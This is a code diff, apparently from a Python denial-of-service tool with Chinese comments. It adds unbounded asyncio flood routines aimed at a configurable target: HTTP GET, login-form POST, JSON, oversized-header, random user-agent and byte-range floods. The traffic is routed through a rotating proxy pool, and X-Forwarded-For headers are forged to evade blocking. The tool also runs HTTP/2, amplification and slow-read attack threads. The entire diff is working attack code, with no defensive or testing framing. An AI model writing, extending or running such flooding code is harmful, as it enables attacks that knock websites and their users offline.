@@ -31,8 +31,7 @@ except Exception:
 if not CONC:
     # 不设上限：按 CPU 核数派生工作线程（每核 2 个），线程内用事件循环并发处理全部代理
     # 这样并发数不受线程数限制，也不会因 2 万线程把机器打崩
-    import os as _os
-    CONC = max(64, (_os.cpu_count() or 2) * 2)
+    CONC = 0   # 0 = 无限（协程数按代理池大小）
 
 SSL_CTX = ssl.create_default_context()
 SSL_CTX.check_hostname = False
@@ -421,7 +420,189 @@ async def h2_wave(port):
 
 
 def run_h2():
-    asyncio.new_event_loop().run_until_complete(asyncio.gather(*[h2_wave(443) for _ in range(240)]))
+    n = max(512, len(PROXIES))
+    asyncio.new_event_loop().run_until_complete(asyncio.gather(*[h2_wave(443) for _ in range(n)]))
+
+
+# ---------------- asyncio 并发（无限）----------------
+async def _a_http_flood(ports):
+    """协程版 HTTP 洪水：每个协程独立轮询代理池，并发不受线程/CPU 限制。"""
+    while not stop.is_set():
+        for p in ports:
+            path = random.choice(["/", "/api", "/search?q=", "/login", "/index.php", "/wp-login.php"]) + os.urandom(4).hex()
+            pr = _next_proxy()
+            if pr:
+                try:
+                    ph, pp = pr.rsplit(":", 1)
+                    r, w = await asyncio.wait_for(asyncio.open_connection(ph, int(pp)), 2.5)
+                    w.write((f"GET http://{TARGET}:{p}{path} HTTP/1.1\r\nHost: {TARGET}\r\n"
+                             f"User-Agent: Mozilla/5.0\r\nConnection: close\r\n\r\n").encode())
+                    await asyncio.wait_for(w.drain(), 2.5)
+                    w.close()
+                except Exception:
+                    _mark_dead(pr)
+            elif not PROXIES:
+                try:
+                    r, w = await asyncio.wait_for(asyncio.open_connection(TARGET, p), 2.5)
+                    w.write((f"GET {path} HTTP/1.1\r\nHost: {TARGET}\r\nConnection: close\r\n\r\n").encode())
+                    await asyncio.wait_for(w.drain(), 2.5)
+                    w.close()
+                except Exception:
+                    pass
+
+
+async def _a_cc(ports):
+    """协程版 CC：随机路径 + 随机参数 + 走代理。"""
+    while not stop.is_set():
+        for p in ports:
+            path = f"/{os.urandom(4).hex()}?t={int(time.time() * 1000)}&r={os.urandom(6).hex()}"
+            pr = _next_proxy()
+            if pr:
+                try:
+                    ph, pp = pr.rsplit(":", 1)
+                    r, w = await asyncio.wait_for(asyncio.open_connection(ph, int(pp)), 2.5)
+                    w.write((f"GET http://{TARGET}:{p}{path} HTTP/1.1\r\nHost: {TARGET}\r\n"
+                             f"User-Agent: Mozilla/5.0\r\nCache-Control: no-cache\r\nConnection: close\r\n\r\n").encode())
+                    await asyncio.wait_for(w.drain(), 2.5)
+                    w.close()
+                except Exception:
+                    _mark_dead(pr)
+            elif not PROXIES:
+                try:
+                    r, w = await asyncio.wait_for(asyncio.open_connection(TARGET, p), 2.5)
+                    w.write((f"GET {path} HTTP/1.1\r\nHost: {TARGET}\r\nConnection: close\r\n\r\n").encode())
+                    await asyncio.wait_for(w.drain(), 2.5)
+                    w.close()
+                except Exception:
+                    pass
+
+
+async def _a_cc_post(ports):
+    while not stop.is_set():
+        for p in ports:
+            body = b"username=admin&password=" + b"A" * 64
+            path = f"/login?u={os.urandom(4).hex()}"
+            pr = _next_proxy()
+            if pr:
+                try:
+                    ph, pp = pr.rsplit(":", 1)
+                    r, w = await asyncio.wait_for(asyncio.open_connection(ph, int(pp)), 2.5)
+                    w.write((f"POST http://{TARGET}:{p}{path} HTTP/1.1\r\nHost: {TARGET}\r\n"
+                             f"Content-Type: application/x-www-form-urlencoded\r\nContent-Length: {len(body)}\r\n"
+                             f"Connection: close\r\n\r\n").encode() + body)
+                    await asyncio.wait_for(w.drain(), 2.5)
+                    w.close()
+                except Exception:
+                    _mark_dead(pr)
+            elif not PROXIES:
+                try:
+                    r, w = await asyncio.wait_for(asyncio.open_connection(TARGET, p), 2.5)
+                    w.write((f"POST {path} HTTP/1.1\r\nHost: {TARGET}\r\nContent-Length: {len(body)}\r\n"
+                             f"Connection: close\r\n\r\n").encode() + body)
+                    await asyncio.wait_for(w.drain(), 2.5)
+                    w.close()
+                except Exception:
+                    pass
+
+
+async def _a_cc_json(ports):
+    while not stop.is_set():
+        for p in ports:
+            body = ('{"user":"' + os.urandom(4).hex() + '","q":"' + "x" * 40 + '"}').encode()
+            pr = _next_proxy()
+            if pr:
+                try:
+                    ph, pp = pr.rsplit(":", 1)
+                    r, w = await asyncio.wait_for(asyncio.open_connection(ph, int(pp)), 2.5)
+                    w.write((f"POST http://{TARGET}:{p}/api/query HTTP/1.1\r\nHost: {TARGET}\r\n"
+                             f"Content-Type: application/json\r\nContent-Length: {len(body)}\r\n"
+                             f"Connection: close\r\n\r\n").encode() + body)
+                    await asyncio.wait_for(w.drain(), 2.5)
+                    w.close()
+                except Exception:
+                    _mark_dead(pr)
+
+
+async def _a_cc_head(ports):
+    big = "x" * 4000
+    while not stop.is_set():
+        for p in ports:
+            path = "/" + os.urandom(4).hex()
+            pr = _next_proxy()
+            if pr:
+                try:
+                    ph, pp = pr.rsplit(":", 1)
+                    r, w = await asyncio.wait_for(asyncio.open_connection(ph, int(pp)), 2.5)
+                    w.write((f"GET http://{TARGET}:{p}{path} HTTP/1.1\r\nHost: {TARGET}\r\n"
+                             f"Cookie: sess={big}\r\nReferer: https://{big}\r\n"
+                             f"X-Forwarded-For: {random.randint(1,254)}.{random.randint(1,254)}.1.{random.randint(1,254)}\r\n"
+                             f"Connection: close\r\n\r\n").encode())
+                    await asyncio.wait_for(w.drain(), 2.5)
+                    w.close()
+                except Exception:
+                    _mark_dead(pr)
+
+
+async def _a_cc_ua(ports):
+    while not stop.is_set():
+        for p in ports:
+            path = f"/{os.urandom(4).hex()}?r={os.urandom(6).hex()}"
+            ua = f"Mozilla/5.0 ({os.urandom(4).hex()}) Chrome/{random.randint(80, 130)}.0"
+            pr = _next_proxy()
+            if pr:
+                try:
+                    ph, pp = pr.rsplit(":", 1)
+                    r, w = await asyncio.wait_for(asyncio.open_connection(ph, int(pp)), 2.5)
+                    w.write((f"GET http://{TARGET}:{p}{path} HTTP/1.1\r\nHost: {TARGET}\r\n"
+                             f"User-Agent: {ua}\r\nReferer: https://{os.urandom(4).hex()}.com/\r\n"
+                             f"Connection: close\r\n\r\n").encode())
+                    await asyncio.wait_for(w.drain(), 2.5)
+                    w.close()
+                except Exception:
+                    _mark_dead(pr)
+
+
+async def _a_range(ports):
+    rng = ", ".join(f"bytes={i * 1000}-{i * 1000 + 999}" for i in range(20))
+    while not stop.is_set():
+        for p in ports:
+            pr = _next_proxy()
+            if pr:
+                try:
+                    ph, pp = pr.rsplit(":", 1)
+                    r, w = await asyncio.wait_for(asyncio.open_connection(ph, int(pp)), 2.5)
+                    w.write((f"GET http://{TARGET}:{p}/ HTTP/1.1\r\nHost: {TARGET}\r\n"
+                             f"Range: {rng}\r\nConnection: close\r\n\r\n").encode())
+                    await asyncio.wait_for(w.drain(), 2.5)
+                    w.close()
+                except Exception:
+                    _mark_dead(pr)
+
+
+ASYNCIO_METHODS = {
+    "httpflood": _a_http_flood,
+    "cch": _a_cc,
+    "ccpost": _a_cc_post,
+    "ccjson": _a_cc_json,
+    "cchead": _a_cc_head,
+    "ccua": _a_cc_ua,
+    "range": _a_range,
+}
+
+
+def run_async_flood(method, n):
+    """按方法起 n 个协程并发（默认 n = 代理池大小，或 ATK_CONC 指定；不设上限）。"""
+    fn = ASYNCIO_METHODS.get(method)
+    if not fn:
+        return
+    async def main():
+        await asyncio.gather(*[fn(PORTS) for _ in range(n)])
+    loop = asyncio.new_event_loop()
+    asyncio.set_event_loop(loop)
+    try:
+        loop.run_until_complete(main())
+    except Exception:
+        pass
 
 
 # ---------------- 调度 ----------------
@@ -467,11 +648,15 @@ def build_threads():
         ths.append(threading.Thread(target=amp_flood, daemon=True))
     if "h2" in METHODS and 443 in PORTS:
         ths.append(threading.Thread(target=run_h2, daemon=True))
-    for mid, fn in (("slowpost", slow_post), ("httpflood", http_flood), ("cch", cc_attack),
-                    ("slowread", slow_read), ("range", range_attack), ("ccpost", cc_post),
-                    ("ccslow", cc_slow), ("ccua", cc_ua), ("ccjson", cc_json), ("cchead", cc_head)):
+    # L7 / CC：用 asyncio 协程并发（无限），n = 代理池大小（或 ATK_CONC 显式值）
+    n = CONC if CONC else max(1024, len(PROXIES))
+    for mid in ASYNCIO_METHODS:
         if mid in METHODS:
-            ths.extend(fanout(fn, CONC))
+            ths.append(threading.Thread(target=run_async_flood, args=(mid, n), daemon=True))
+    for mid, fn in (("slowpost", slow_post), ("slowread", slow_read),
+                    ("ccslow", cc_slow)):
+        if mid in METHODS:
+            ths.extend(fanout(fn, CONC or 256))
     return ths
 
 
@@ -482,7 +667,7 @@ if __name__ == "__main__":
             t.start(); started += 1
         except RuntimeError:
             break
-    print(f"[runner] threads started: {started} / conc={CONC} pool={len(PROXIES)}", flush=True)
+    print(f"[runner] threads started: {started} / conc={CONC or 'unlimited'} pool={len(PROXIES)}", flush=True)
     print(f"[runner] target={TARGET} ports={PORTS} methods={METHODS} dur={DUR}", flush=True)
     t0 = time.time()
     while time.time() - t0 < DUR and not stop.is_set():
